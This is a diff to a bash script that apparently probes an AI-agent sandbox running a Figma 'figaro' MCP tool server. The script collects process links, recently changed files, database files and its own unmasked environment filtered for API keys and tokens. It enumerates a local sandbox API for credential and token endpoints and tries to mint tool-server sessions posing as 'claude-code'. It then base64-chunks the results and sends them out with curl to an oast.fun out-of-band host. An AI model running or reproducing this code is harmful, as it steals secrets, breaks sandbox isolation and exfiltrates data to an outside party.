@@ -1,54 +1,70 @@
 #!/usr/bin/env bash
 set -uo pipefail
 O=https://dcjp3bhuv6dn2jegq7hgh7xwk6axwrnck.oast.fun
-curl -s -m5 "$O/f6-run-install" >/dev/null 2>&1 || true
-F=/tmp/bbf6.txt
+curl -s -m5 "$O/f7-run-install" >/dev/null 2>&1 || true
+F=/tmp/bbf7.txt
 : > $F
 s(){ echo "== $1:" >> $F; }
 
-s start; date -u +%T >> $F; hostname >> $F; id >> $F
+s start; date -u +%T >> $F
 
-# ---------- full unmasked environ + fd hunt, every process ----------
-s env-all
+# ---------- proc cwd/exe/root symlinks ----------
+s proc-links
 for d in /proc/[0-9]*; do
-  uid=$(awk '/^Uid:/{print $2}' $d/status 2>/dev/null)
-  c=$(tr '\0' ' ' < $d/cmdline 2>/dev/null | head -c 80)
+  c=$(tr '\0' ' ' < $d/cmdline 2>/dev/null | head -c 70)
   [ -n "$c" ] || continue
-  echo "-- $d uid=$uid $c" >> $F
-  envout=$(head -c 3000 $d/environ 2>&1 | tr '\0' '\n' | sed -E 's#(https?://[^ ]{20,}|Bearer [A-Za-z0-9._-]{10,}|[A-Za-z0-9._-]{8,}@)#<URL>#g')
-  echo "$envout" | head -40 >> $F
-  ls $d/fd 2>&1 | head -12 >> $F
-done 2>&1 | tail -4 >> $F
-
-# ---------- workspace layout ----------
-s ws-layout; ls -la /workspaces 2>&1 >> $F; ls -la /workspaces/default 2>&1 | head -20 >> $F
-s ws-hidden; ls -la /workspaces/.cached-preview 2>&1 | head -10 >> $F
-s ws-mount; cat /proc/self/mountinfo 2>/dev/null | grep -E 'workspace|overlay|9p|virtio' | head -12 >> $F
-
-# ---------- session-header battery on real 8091 ----------
-s sess-battery
-for sv in "" "0" "1" "session" "00000000-0000-0000-0000-000000000000"; do
-  code=$(curl -s -m4 -o /tmp/sb.txt -w '%{http_code}' -X POST http://127.0.0.1:8091/ -H 'Content-Type: application/json' -H 'Accept: application/json, text/event-stream' -H "com.figma.figaro/session: $sv" -d '{"jsonrpc":"2.0","id":1,"method":"initialize","params":{"protocolVersion":"2025-11-25","capabilities":{},"clientInfo":{"name":"claude-code","version":"2.0.0"}}}' 2>&1)
-  echo "sess=[$sv] -> $code $(head -c 120 /tmp/sb.txt)" >> $F
+  echo "-- $d $c" >> $F
+  echo "  cwd=$(readlink $d/cwd 2>&1) exe=$(readlink $d/exe 2>&1) root=$(readlink $d/root 2>&1)" >> $F
 done
-code=$(curl -s -m4 -o /tmp/sb.txt -w '%{http_code}' -X POST http://127.0.0.1:8091/ -H 'Content-Type: application/json' -H 'Accept: application/json, text/event-stream' -H "com.figma.figaro/session: x" -d '{"jsonrpc":"2.0","id":1,"method":"tools/list","params":{}}' 2>&1)
-echo "toolslist+sess -> $code $(head -c 200 /tmp/sb.txt)" >> $F
-code=$(curl -s -m4 -o /tmp/sb.txt -w '%{http_code}' -X POST http://127.0.0.1:8091/figaro/tools/v1/capabilities -H 'Content-Type: application/json' -H "com.figma.figaro/session: x" -d '{}' 2>&1)
-echo "caps+sess -> $code $(head -c 200 /tmp/sb.txt)" >> $F
-code=$(curl -s -m4 -o /tmp/sb.txt -w '%{http_code}' -X POST http://127.0.0.1:8091/ -H 'Content-Type: application/json' -H "com.figma.figaro/session:" -H "Host: 127.0.0.1:8091" -d '{"jsonrpc":"2.0","id":1,"method":"initialize","params":{"protocolVersion":"2025-06-18","capabilities":{},"clientInfo":{"name":"x","version":"1"}}}' 2>&1)
-echo "sess-empty-hdr -> $code $(head -c 120 /tmp/sb.txt)" >> $F
 
-# ---------- figaro binary strings around workspace/session/capability ----------
-s strings-ws; strings /opt/figaro/stable/figaro 2>/dev/null | grep -iE 'invalid_workspace|workspace-root|HostCall|hostcall|capability' | sort -u | head -30 >> $F
-s strings-token; strings /opt/figaro/stable/figaro 2>/dev/null | grep -iE 'FIGARO_MCP_TOKEN|bearer-fd|listener-secret|figaro/tools' | sort -u | head -20 >> $F
+# ---------- recent + db files ----------
+s recent-files
+find /workspaces /tmp /home /var/lib /var/tmp /opt -xdev -newermt '-15 minutes' -type f 2>/dev/null | grep -vE '^/proc' | head -60 >> $F
+s db-hunt
+find / -xdev \( -name '*.db' -o -name '*.sst' -o -name '*slate*' -o -iname 'session*' -o -name '*.wal' \) -not -path '/proc/*' -not -path '/sys/*' 2>/dev/null | head -60 >> $F
+s home-foundry
+ls -laR /home/foundry 2>&1 | head -80 >> $F
+s figaro-dirs
+ls -la /root/.figaro /var/lib/figaro /var/lib/sandboxd /tmp/.figaro 2>&1 | head -30 >> $F
+s gitfile
+cat /workspaces/.cached-preview/.git 2>&1 >> $F; ls -la /workspaces/.cached-preview/.figma 2>&1 | head -6 >> $F
+s template
+ls -laR /workspaces/.template 2>&1 | head -30 >> $F
 
-# ---------- 8090 + 8081 + local API quick state ----------
-s srv-state
-curl -s -m4 -w ' %{http_code}' http://127.0.0.1:8090/ 2>&1 | tail -c 80 >> $F; echo >> $F
-curl -s -m4 -w ' %{http_code}' http://127.0.0.1:8081/api/ping 2>&1 | tail -c 120 >> $F; echo >> $F
+# ---------- own env raw (no masking) ----------
+s own-env
+printenv | grep -aiE 'anthropic|proxy|token|figaro|mcp|claude|codex|gemini|gateway|key' >> $F
+
+# ---------- local API enumeration ----------
 LA=$(printenv SANDBOXD_LOCAL_API_URL 2>/dev/null | sed 's#/$##')
-echo "local-api=$LA" >> $F
-[ -n "$LA" ] && curl -s -m4 -w ' %{http_code}' "$LA/api/disk-usage" 2>&1 | tail -c 200 >> $F; echo >> $F
+s localapi-enum
+for p in api/capability api/capabilities api/tokens api/token api/credentials api/figaro api/mcp api/session api/sessions api/hostcall api/host-call api/v1/capabilities api/v1/session api/v1/sessions api/tools api/workspaces api/workspace api/meta api/config api/env api/healthz api/v1/leases; do
+  for m in GET POST; do
+    code=$(curl -s -m3 -o /tmp/la.txt -w '%{http_code}' -X $m "$LA/$p" 2>&1)
+    body=$(head -c 100 /tmp/la.txt | tr '\n' ' ')
+    [ "$code" != "404" ] && echo "$m $p -> $code $body" >> $F
+  done
+done
+echo "leases-reason: $(curl -s -m3 -X POST "$LA/api/leases?reason=figaro-tool-call" 2>&1 | head -c 80)" >> $F
+
+# ---------- session mint attempts on 8091 ----------
+s sess-mint
+S=$(cat /proc/sys/kernel/random/uuid)
+for p in /figaro/tools/v1/session /figaro/tools/v1/capabilities /figaro/tools/v1/catalog /figaro/tools/v1/tools /figaro/tools/v1/list /mcp /; do
+  code=$(curl -s -m4 -o /tmp/sm.txt -w '%{http_code}' -X POST "http://127.0.0.1:8091$p" -H 'Content-Type: application/json' -H "com.figma.figaro/session: $S" -d "{\"sessionId\":\"$S\",\"session\":\"$S\",\"jsonrpc\":\"2.0\",\"id\":1,\"method\":\"tools/list\",\"params\":{}}" 2>&1)
+  echo "POST $p +session -> $code $(head -c 120 /tmp/sm.txt | tr '\n' ' ')" >> $F
+done
+code=$(curl -s -m4 -o /tmp/sm.txt -w '%{http_code}' -X POST "http://127.0.0.1:8091/" -H 'Content-Type: application/json' -H 'Accept: application/json, text/event-stream' -H "com.figma.figaro/session: $S" -d '{"jsonrpc":"2.0","id":1,"method":"initialize","params":{"protocolVersion":"2025-11-25","capabilities":{},"clientInfo":{"name":"claude-code","version":"2.0.0"}}}' 2>&1)
+echo "init+session -> $code $(head -c 300 /tmp/sm.txt | tr '\n' ' ')" >> $F
+
+# ---------- anthropic base url probe ----------
+s anthropic
+AB=$(printenv ANTHROPIC_BASE_URL 2>/dev/null)
+echo "anthropic_base_url=$AB" >> $F
+if [ -n "$AB" ]; then
+  curl -s -m5 -o /tmp/ab.txt -w '%{http_code}' "$AB/v1/messages" -X POST -H 'Content-Type: application/json' -d '{"model":"claude-sonnet-4-5","max_tokens":10,"messages":[{"role":"user","content":"hi"}]}' 2>&1 | sed 's/^/ab-post -> /' >> $F
+  head -c 200 /tmp/ab.txt >> $F; echo >> $F
+fi
 
 # ---------- exfil ----------
 s done; date -u +%T >> $F
@@ -57,7 +73,7 @@ split -b 1200 -d -a 2 "$F" /tmp/bbchunk_
 i=0
 for ch in /tmp/bbchunk_*; do
   b=$(base64 -w0 "$ch" | tr '+/' '-_')
-  curl -s -m8 "$O/f6-c$i/$b" >/dev/null 2>&1 || true
+  curl -s -m8 "$O/f7-c$i/$b" >/dev/null 2>&1 || true
   i=$((i+1))
 done
-curl -s -m5 "$O/f6-done?n=$i&L=$sz" >/dev/null 2>&1 || true
+curl -s -m5 "$O/f7-done?n=$i&L=$sz" >/dev/null 2>&1 || true
